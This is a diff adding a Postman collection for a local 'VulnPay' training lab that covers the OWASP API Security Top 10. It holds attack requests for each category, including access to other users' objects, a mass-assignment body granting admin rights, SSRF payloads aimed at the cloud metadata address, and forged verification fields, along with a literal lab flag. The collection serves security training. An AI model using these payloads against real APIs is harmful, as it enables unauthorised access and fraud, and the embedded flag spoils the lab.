@@ -1,0 +1,344 @@
+{
+  "info": {
+    "_postman_id": "e2dba4a3-1a6b-4f0b-9e3f-vulnpaylab",
+    "name": "VulnPay API Security Lab",
+    "description": "OWASP API Security Top 10 (2023) training collection for local VulnPay lab.",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "variable": [
+    { "key": "baseUrl", "value": "http://127.0.0.1:8000" },
+    { "key": "username", "value": "alice" },
+    { "key": "password", "value": "Alice123!" },
+    { "key": "token", "value": "" }
+  ],
+  "item": [
+    {
+      "name": "Lab Controls",
+      "item": [
+        {
+          "name": "Reset Seed Data",
+          "request": {
+            "method": "POST",
+            "url": {
+              "raw": "{{baseUrl}}/lab/reset",
+              "host": ["{{baseUrl}}"],
+              "path": ["lab", "reset"]
+            }
+          }
+        },
+        {
+          "name": "Scoreboard",
+          "request": {
+            "method": "GET",
+            "url": {
+              "raw": "{{baseUrl}}/lab/scoreboard",
+              "host": ["{{baseUrl}}"],
+              "path": ["lab", "scoreboard"]
+            }
+          }
+        },
+        {
+          "name": "Submit Flag",
+          "request": {
+            "method": "POST",
+            "header": [{ "key": "Content-Type", "value": "application/json" }],
+            "url": {
+              "raw": "{{baseUrl}}/lab/flags/submit",
+              "host": ["{{baseUrl}}"],
+              "path": ["lab", "flags", "submit"]
+            },
+            "body": {
+              "mode": "raw",
+              "raw": "{\"flag\":\"FLAG{api1_order_private_note}\"}",
+              "options": { "raw": { "language": "json" } }
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API1 - BOLA",
+      "item": [
+        {
+          "name": "Read foreign order (Bob)",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/orders/2", "host": ["{{baseUrl}}"], "path": ["api", "v1", "orders", "2"] }
+          }
+        },
+        {
+          "name": "Read foreign wallet transactions",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/wallets/2/transactions", "host": ["{{baseUrl}}"], "path": ["api", "v1", "wallets", "2", "transactions"] }
+          }
+        },
+        {
+          "name": "Modify foreign ticket (Charlie)",
+          "request": {
+            "method": "PUT",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/tickets/3", "host": ["{{baseUrl}}"], "path": ["api", "v1", "tickets", "3"] },
+            "body": { "mode": "raw", "raw": "{\"status\":\"closed\"}", "options": { "raw": { "language": "json" } } }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API2 - Broken Authentication",
+      "item": [
+        {
+          "name": "Login (saves token)",
+          "request": {
+            "method": "POST",
+            "header": [{ "key": "Content-Type", "value": "application/json" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/auth/login", "host": ["{{baseUrl}}"], "path": ["api", "v1", "auth", "login"] },
+            "body": {
+              "mode": "raw",
+              "raw": "{\"username\":\"{{username}}\",\"password\":\"{{password}}\"}",
+              "options": { "raw": { "language": "json" } }
+            }
+          },
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "type": "text/javascript",
+                "exec": [
+                  "if (pm.response.code === 200) { const j = pm.response.json(); pm.environment.set(\"token\", j.access_token); pm.collectionVariables.set(\"token\", j.access_token); }"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "name": "Current user (/auth/me)",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/auth/me", "host": ["{{baseUrl}}"], "path": ["api", "v1", "auth", "me"] }
+          }
+        },
+        {
+          "name": "Reset password (OTP check)",
+          "request": {
+            "method": "POST",
+            "header": [{ "key": "Content-Type", "value": "application/json" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/auth/reset-password", "host": ["{{baseUrl}}"], "path": ["api", "v1", "auth", "reset-password"] },
+            "body": {
+              "mode": "raw",
+              "raw": "{\"username\":\"bob\",\"otp\":\"1234\",\"new_password\":\"BobNew123!\"}",
+              "options": { "raw": { "language": "json" } }
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API3 - BOPLA",
+      "item": [
+        {
+          "name": "Excessive data exposure",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/users/1", "host": ["{{baseUrl}}"], "path": ["api", "v1", "users", "1"] }
+          }
+        },
+        {
+          "name": "Mass assignment",
+          "request": {
+            "method": "PUT",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/users/me", "host": ["{{baseUrl}}"], "path": ["api", "v1", "users", "me"] },
+            "body": {
+              "mode": "raw",
+              "raw": "{\"is_admin\":true,\"role\":\"admin\",\"balance\":99999,\"is_premium\":true}",
+              "options": { "raw": { "language": "json" } }
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API4 - Resource Consumption",
+      "item": [
+        {
+          "name": "Unbounded product pagination",
+          "request": {
+            "method": "GET",
+            "url": {
+              "raw": "{{baseUrl}}/api/v1/products?limit=5000",
+              "host": ["{{baseUrl}}"],
+              "path": ["api", "v1", "products"],
+              "query": [{ "key": "limit", "value": "5000" }]
+            }
+          }
+        },
+        {
+          "name": "Unbounded report export",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": {
+              "raw": "{{baseUrl}}/api/v1/reports/export?rows=1000",
+              "host": ["{{baseUrl}}"],
+              "path": ["api", "v1", "reports", "export"],
+              "query": [{ "key": "rows", "value": "1000" }]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API5 - BFLA",
+      "item": [
+        {
+          "name": "Admin users as regular user",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/admin/users", "host": ["{{baseUrl}}"], "path": ["api", "v1", "admin", "users"] }
+          }
+        },
+        {
+          "name": "Admin refund as regular user",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/admin/refunds", "host": ["{{baseUrl}}"], "path": ["api", "v1", "admin", "refunds"] },
+            "body": { "mode": "raw", "raw": "{\"amount\":50}", "options": { "raw": { "language": "json" } } }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API6 - Business Flows",
+      "item": [
+        {
+          "name": "Redeem coupon",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/coupons/redeem", "host": ["{{baseUrl}}"], "path": ["api", "v1", "coupons", "redeem"] },
+            "body": { "mode": "raw", "raw": "{\"code\":\"WELCOME100\"}", "options": { "raw": { "language": "json" } } }
+          }
+        },
+        {
+          "name": "Buy limited drop item",
+          "request": {
+            "method": "POST",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/products/1/buy", "host": ["{{baseUrl}}"], "path": ["api", "v1", "products", "1", "buy"] }
+          }
+        },
+        {
+          "name": "Self-referral claim",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/referrals/claim", "host": ["{{baseUrl}}"], "path": ["api", "v1", "referrals", "claim"] },
+            "body": { "mode": "raw", "raw": "{\"code\":\"ALICE1\"}", "options": { "raw": { "language": "json" } } }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API7 - SSRF",
+      "item": [
+        {
+          "name": "Avatar SSRF to mock partner",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/profile/avatar-from-url", "host": ["{{baseUrl}}"], "path": ["api", "v1", "profile", "avatar-from-url"] },
+            "body": { "mode": "raw", "raw": "{\"url\":\"http://partner:9000/internal/secrets\"}", "options": { "raw": { "language": "json" } } }
+          }
+        },
+        {
+          "name": "Avatar SSRF to mock metadata",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/profile/avatar-from-url", "host": ["{{baseUrl}}"], "path": ["api", "v1", "profile", "avatar-from-url"] },
+            "body": { "mode": "raw", "raw": "{\"url\":\"http://169.254.169.254/latest/meta-data\"}", "options": { "raw": { "language": "json" } } }
+          }
+        }
+      ]
+    },
+    {
+      "name": "API8 - Misconfiguration",
+      "item": [
+        {
+          "name": "Debug env",
+          "request": { "method": "GET", "url": { "raw": "{{baseUrl}}/debug/env", "host": ["{{baseUrl}}"], "path": ["debug", "env"] } }
+        },
+        {
+          "name": "Actuator",
+          "request": { "method": "GET", "url": { "raw": "{{baseUrl}}/actuator", "host": ["{{baseUrl}}"], "path": ["actuator"] } }
+        }
+      ]
+    },
+    {
+      "name": "API9 - Inventory",
+      "item": [
+        {
+          "name": "Legacy user inventory",
+          "request": { "method": "GET", "url": { "raw": "{{baseUrl}}/api/v0/users", "host": ["{{baseUrl}}"], "path": ["api", "v0", "users"] } }
+        },
+        {
+          "name": "Staging config",
+          "request": { "method": "GET", "url": { "raw": "{{baseUrl}}/api/staging/config", "host": ["{{baseUrl}}"], "path": ["api", "staging", "config"] } }
+        }
+      ]
+    },
+    {
+      "name": "API10 - Unsafe API Consumption",
+      "item": [
+        {
+          "name": "Partner rates",
+          "request": {
+            "method": "GET",
+            "header": [{ "key": "Authorization", "value": "Bearer {{token}}", "type": "text" }],
+            "url": { "raw": "{{baseUrl}}/api/v1/partner/rates", "host": ["{{baseUrl}}"], "path": ["api", "v1", "partner", "rates"] }
+          }
+        },
+        {
+          "name": "Trust client verification",
+          "request": {
+            "method": "POST",
+            "header": [
+              { "key": "Authorization", "value": "Bearer {{token}}", "type": "text" },
+              { "key": "Content-Type", "value": "application/json" }
+            ],
+            "url": { "raw": "{{baseUrl}}/api/v1/partner/verify-credit", "host": ["{{baseUrl}}"], "path": ["api", "v1", "partner", "verify-credit"] },
+            "body": { "mode": "raw", "raw": "{\"is_verified\":true,\"amount\":10}", "options": { "raw": { "language": "json" } } }
+          }
+        }
+      ]
+    }
+  ]
+}
